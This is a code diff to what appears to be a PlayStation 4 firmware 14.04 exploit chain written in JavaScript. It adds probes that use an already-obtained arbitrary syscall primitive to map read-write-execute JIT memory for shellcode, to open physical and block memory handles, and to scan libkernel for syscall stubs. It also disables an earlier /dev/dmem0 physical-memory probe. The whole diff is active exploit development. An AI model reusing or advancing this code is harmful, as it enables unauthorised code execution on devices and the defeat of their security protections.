@@ -1285,6 +1285,88 @@ async function attempt(ctx, opts) {
       } catch(e) { say("[surf] vmquery ex: " + e.message); } }
 
     } catch(e) { say("[surf] probe exception: " + e.message); } }
+    // --- direct PS4 syscall probe (bypass stub scan) ---
+    // jitshm_create(533): name, size, flags — returns fd for RWX mapping
+    if (is1404) { try {
+      const _jname = cstr("jit0");
+      let _dj = sc(533, _jname.at, 0x10000, 0).i32;
+      say("[direct] sc(533) jitshm fd=" + _dj + " e=" + host().errno());
+      if (_dj < 0) {
+        _dj = sc(533, 0, 0x10000, 0).i32;
+        say("[direct] sc(533) jitshm(null) fd=" + _dj + " e=" + host().errno());
+      }
+      if (_dj >= 0) {
+        const _jmm = sc(S.mmap, 0, 0x10000, 7, 1, _dj, 0); // PROT_RWX MAP_SHARED
+        const _jva = _jmm.lo >>> 0;
+        say("[direct] jitshm mmap va=0x"+_jva.toString(16)+" e="+host().errno());
+        if (_jva !== 0xffffffff) {
+          say("[direct] *** RWX MAPPED — jit shellcode path open");
+        }
+        sc(S.close, _dj);
+      }
+    } catch(e) { say("[direct] jitshm ex: " + e.message); } }
+
+    // physhm_open(629): struct{type:u32,...}, size, flags
+    if (is1404) { try {
+      for (let _pt = 0; _pt <= 2; _pt++) {
+        const _pa = alloc(32); wipe(_pa, 32);
+        _pa.dv.setUint32(0, _pt, true);
+        const _pfd = sc(629, _pa.at, 0x10000, 0).i32;
+        say("[direct] sc(629) physhm type=" + _pt + " fd=" + _pfd + " e=" + host().errno());
+        if (_pfd >= 0) { sc(S.close, _pfd); break; }
+        if (host().errno() !== 22 && host().errno() !== 1) break; // stop on unexpected errno
+      }
+    } catch(e) { say("[direct] physhm ex: " + e.message); } }
+
+    // blockpool_open(653)
+    if (is1404) { try {
+      const _bfd = sc(653, 0, 0, 0).i32;
+      say("[direct] sc(653) blockpool fd=" + _bfd + " e=" + host().errno());
+      if (_bfd >= 0) sc(S.close, _bfd);
+    } catch(e) { say("[direct] blockpool ex: " + e.message); } }
+
+    // ipmimgr_call(622): op, a, b, c, d
+    if (is1404) { try {
+      const _imr = sc(622, 0, 0, 0, 0, 0).i32;
+      say("[direct] sc(622) ipmimgr op=0 rv=" + _imr + " e=" + host().errno());
+    } catch(e) { say("[direct] ipmimgr ex: " + e.message); } }
+
+    // Extended libkernel stub scan: 256 KB, no byte-7 filter
+    // The 0x49 byte-7 check may be wrong for 14.04's libkernel layout.
+    if (is1404) { try {
+      const _sp2 = host().p;
+      const _lk2 = host().libkernelBase;
+      if (_lk2) {
+        const _ext_limit = 0x40000; // 256 KB
+        const _ext_probes = [533, 622, 629, 653, 547];
+        const _extFound = {};
+        for (let _o = 0; _o < _ext_limit; _o += 4) {
+          const _q = _sp2.read8(_lk2.add32(_o));
+          if ((_q.low & 0x00ffffff) !== 0xc0c748) continue;
+          const _n = ((_q.low >>> 24) | ((_q.hi & 0x00ffffff) << 8)) >>> 0;
+          if (_n >= 400 && _n <= 700) { // plausible PS4 syscall range
+            for (let _pi = 0; _pi < _ext_probes.length; _pi++) {
+              if (_n === _ext_probes[_pi] && !_extFound[_n]) {
+                _extFound[_n] = _o;
+              }
+            }
+          }
+        }
+        say("[surf] ext-scan 256k: " + _ext_probes.map(function(n){
+          return n + "=" + (_extFound[n] !== undefined ? "0x"+_extFound[n].toString(16) : "missing");
+        }).join(" "));
+        // also dump the byte-7 value for each found stub so we can fix the pattern
+        for (let _pi = 0; _pi < _ext_probes.length; _pi++) {
+          const _n2 = _ext_probes[_pi];
+          if (_extFound[_n2] !== undefined) {
+            const _q2 = _sp2.read8(_lk2.add32(_extFound[_n2]));
+            const _b7 = (_q2.hi >>> 24) & 0xff;
+            say("[surf] stub "+_n2+" byte7=0x"+_b7.toString(16));
+          }
+        }
+      }
+    } catch(e) { say("[direct] ext-scan ex: " + e.message); } }
+
 
 // --- APM pre-flight probe ---
   {
@@ -1533,8 +1615,8 @@ async function attempt(ctx, opts) {
       }
     }
   }
-  // --- dmem0 ioctl+mmap probe (14.04: fd-UAF dead; test physical-mem interface) ---
-  if (is1404) { try {
+  // --- dmem0 probe DISABLED (ioctls sandbox-blocked, mmap EPERM on all PAs) ---
+  if (false) { try {
     say("[dmem] probing /dev/dmem0 ioctl+mmap interface ...");
     const _dmFd = sc(S.open, cstr("/dev/dmem0").at, 2).i32;  // O_RDWR
     if (_dmFd < 0) {
